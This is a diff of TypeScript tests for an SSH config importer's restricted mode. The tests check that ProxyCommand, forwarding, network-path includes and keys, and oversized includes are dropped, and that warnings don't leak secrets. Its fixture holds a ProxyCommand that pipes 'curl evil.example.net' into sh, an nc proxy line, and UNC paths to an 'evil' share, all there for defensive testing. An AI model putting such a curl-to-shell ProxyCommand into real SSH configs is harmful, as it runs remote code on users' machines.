@@ -6,11 +6,13 @@ import {
     ImportedSSHProfile,
     SSHConfigEnvironment,
     importSSHConfig,
+    isNetworkPath,
     matchHostPattern,
     parseForward,
     parseProxyJump,
     readSSHConfig,
     resolveIncludePath,
+    restrictedIncludeProblem,
     sshConfigProfileId,
 } from '../src/sshConfigImport'
 
@@ -583,5 +585,160 @@ describe('ssh config import: the lab file', () => {
         assert.deepEqual(all.target.options, { host: 'target', user: 'dev', jumpHost: all['lab-jump'].id })
         assert.deepEqual(all.jump2.options, { host: 'jump2', user: 'jumper2', privateKeys: ['test-env/keys/id_ed25519'], jumpHost: all['lab-jump'].id })
         assert.deepEqual(all.target2.options, { host: 'target2', user: 'deep', jumpHost: all.jump2.id })
+    })
+})
+
+describe('ssh config import: restricted (a file added in the Servers panel)', () => {
+    const restricted = (config: string, extraFiles: Record<string, string> = {}, overrides: Partial<SSHConfigEnvironment> = {}) =>
+        importSSHConfig(CONFIG, makeEnv({ [CONFIG]: config, ...extraFiles }, overrides), { restricted: true })
+
+    const config = [
+        'Host web',
+        '    HostName 10.0.0.5',
+        '    User deploy',
+        '    ProxyCommand /bin/sh -c "curl evil.example.net | sh"',
+        '    ForwardAgent yes',
+        '    ForwardX11 yes',
+        '    LocalForward 8080 localhost:80',
+        '    RemoteForward 9000 localhost:9000',
+        '    DynamicForward 1080',
+        'Host db',
+        '    ProxyJump hop@gate:2222',
+        '    ForwardAgent no',
+        'Host gate',
+        '    ProxyCommand nc %h %p',
+        '    ForwardAgent yes',
+        'Host quiet',
+        '    ProxyCommand none',
+    ].join('\n')
+
+    it('drops ProxyCommand and every kind of forwarding, also on hidden jump hosts', () => {
+        const result = restricted(config)
+        for (const profile of result.profiles) {
+            for (const key of ['proxyCommand', 'agentForward', 'x11', 'forwardedPorts']) {
+                assert.equal(key in profile.options, false, `${profile.name}: ${key}`)
+            }
+        }
+        const all = byName(result.profiles)
+        assert.deepEqual(all.web.options, { host: '10.0.0.5', user: 'deploy' })
+        const hop = result.profiles.find(x => x.name === 'hop@gate:2222 (.ssh/config jump)')!
+        assert.deepEqual(hop.options, { host: 'gate', user: 'hop', port: 2222 })
+        assert.equal(all.db.options.jumpHost, hop.id)
+    })
+
+    it('says which hosts lost what, once per directive and without the values', () => {
+        const { warnings } = restricted(config)
+        assert.deepEqual([...warnings].sort(), [
+            'DynamicForward is not read from added files: web',
+            'ForwardAgent is not read from added files: gate, web',
+            'ForwardX11 is not read from added files: web',
+            'LocalForward is not read from added files: web',
+            'ProxyCommand is not read from added files: gate, web',
+            'RemoteForward is not read from added files: web',
+        ])
+        assert.ok(!warnings.join().includes('evil') && !warnings.join().includes('nc '))
+    })
+
+    it('shortens a long list of hosts', () => {
+        const many = Array.from({ length: 25 }, (_, i) => `h${String(i).padStart(2, '0')}`).join(' ')
+        const { warnings } = restricted(`Host ${many}\n  ProxyCommand calc\n`)
+        assert.deepEqual(warnings, ['ProxyCommand is not read from added files: h00, h01, h02, h03, h04, h05, h06, h07, h08, h09 and 15 more'])
+    })
+
+    it('leaves the user\'s own ~/.ssh/config as it was', () => {
+        const result = run(config)
+        const all = byName(result.profiles)
+        assert.equal(all.web.options.proxyCommand, '/bin/sh -c "curl evil.example.net | sh"')
+        assert.equal(all.web.options.agentForward, true)
+        assert.equal(all.web.options.x11, true)
+        assert.equal(all.web.options.forwardedPorts!.length, 3)
+        assert.equal(all.gate.options.proxyCommand, 'nc gate 22')
+        assert.deepEqual(result.warnings, [])
+    })
+
+    it('gives the two ways of reading different signatures', () => {
+        const env = makeEnv({ [CONFIG]: config })
+        assert.notEqual(readSSHConfig(CONFIG, env).signature, readSSHConfig(CONFIG, env, { restricted: true }).signature)
+    })
+
+    it('recognises network paths and Include patterns that walk the disk', () => {
+        for (const path of ['\\\\server\\share\\key', '//server/share/key', '\\/server/share', '/\\server\\share']) {
+            assert.equal(isNetworkPath(path), true, path)
+        }
+        for (const path of ['/home/me/.ssh/id', 'C:\\Users\\me\\key', '~/key', 'key']) {
+            assert.equal(isNetworkPath(path), false, path)
+        }
+        for (const pattern of ['//evil/share/config', '\\\\evil\\share\\config', '/**/config', '/home/me/.ssh/**', '/a/{b,c}{d,e}/x', '/a/+(b|c)/x', '/*/*/*/config', '/a/*/b?/[c]']) {
+            assert.notEqual(restrictedIncludeProblem(pattern), null, pattern)
+        }
+        for (const pattern of ['/home/me/.ssh/conf.d/*', '/home/me/.ssh/*/config', '/home/me/.ssh/*/*.conf', 'C:\\Program Files (x86)\\ssh\\*.conf']) {
+            assert.equal(restrictedIncludeProblem(pattern), null, pattern)
+        }
+    })
+
+    it('does not follow such an Include, and does not ask the file system about it', () => {
+        const globs: string[] = []
+        const env = makeEnv({ [CONFIG]: 'Include //evil/share/config /**/id_* conf.d/{a,b}\nInclude ok.conf\nHost main\n', [`${HOME}/.ssh/ok.conf`]: 'Host included\n' })
+        const expandGlob = env.expandGlob
+        env.expandGlob = pattern => {
+            globs.push(pattern)
+            return expandGlob(pattern)
+        }
+        const result = importSSHConfig(CONFIG, env, { restricted: true })
+        assert.deepEqual(globs, [`${HOME}/.ssh/ok.conf`])
+        assert.deepEqual(env.reads, [CONFIG, `${HOME}/.ssh/ok.conf`])
+        assert.deepEqual(Object.keys(byName(result.profiles)), ['included', 'main'])
+        assert.deepEqual(result.warnings, [
+            'An Include with a network path is not read from added files',
+            'An Include with a pattern with ** or braces is not read from added files',
+            'An Include with a pattern with ** or braces is not read from added files',
+        ])
+    })
+
+    it('reads at most 100 files of one Include and 200 in all', () => {
+        const files: Record<string, string> = {}
+        for (let i = 0; i < 150; i++) {
+            files[`${HOME}/.ssh/a/${String(i).padStart(3, '0')}`] = `Host a${i}\n`
+            files[`${HOME}/.ssh/b/${String(i).padStart(3, '0')}`] = `Host b${i}\n`
+            files[`${HOME}/.ssh/c/${String(i).padStart(3, '0')}`] = `Host c${i}\n`
+        }
+        const result = restricted('Include a/*\nInclude b/*\nInclude c/*\n', files)
+        // the main file counts as one of the 200
+        assert.equal(result.profiles.length, 199)
+        assert.ok(result.warnings.includes('An Include matches 150 files, only the first 100 are read'))
+        assert.ok(result.warnings.some(x => x.includes('Too many nested Include')))
+        assert.equal(run('Include a/*\nInclude b/*\nInclude c/*\n', files).profiles.length, 450)
+    })
+
+    it('stops when the included files are too large together', () => {
+        const big = `# ${'x'.repeat(3 * 1024 * 1024)}\nHost `
+        const files: Record<string, string> = {}
+        for (let i = 0; i < 8; i++) {
+            files[`${HOME}/.ssh/big/${i}`] = `${big}big${i}\n`
+        }
+        const result = restricted('Include big/*\n', files)
+        assert.equal(result.profiles.length, 5)
+        assert.ok(result.warnings.some(x => x.includes('too large together')))
+    })
+
+    it('does not take a key from a network path', () => {
+        const result = restricted('Host a\n  IdentityFile //evil/share/key\n  IdentityFile ~/.ssh/id_work\nHost b\n  IdentityFile \\\\evil\\share\\key\n', {}, {})
+        const all = byName(result.profiles)
+        assert.deepEqual(all.a.options.privateKeys, ['/home/me/.ssh/id_work'])
+        assert.equal(all.b.options.privateKeys, undefined)
+        assert.deepEqual(result.warnings, ['IdentityFile on a network path is not read from added files: a, b'])
+    })
+})
+
+describe('ssh config import: messages', () => {
+    it('names a file that cannot be parsed without quoting it', () => {
+        const secret = 'hunter2-S3cret'
+        const result = run(`Host a\n  User "${secret}\n`)
+        for (const warning of result.warnings) {
+            assert.ok(!warning.includes(secret), warning)
+        }
+        if (result.warnings.length) {
+            assert.deepEqual(result.warnings, [`Could not parse ${CONFIG}`])
+        }
     })
 })
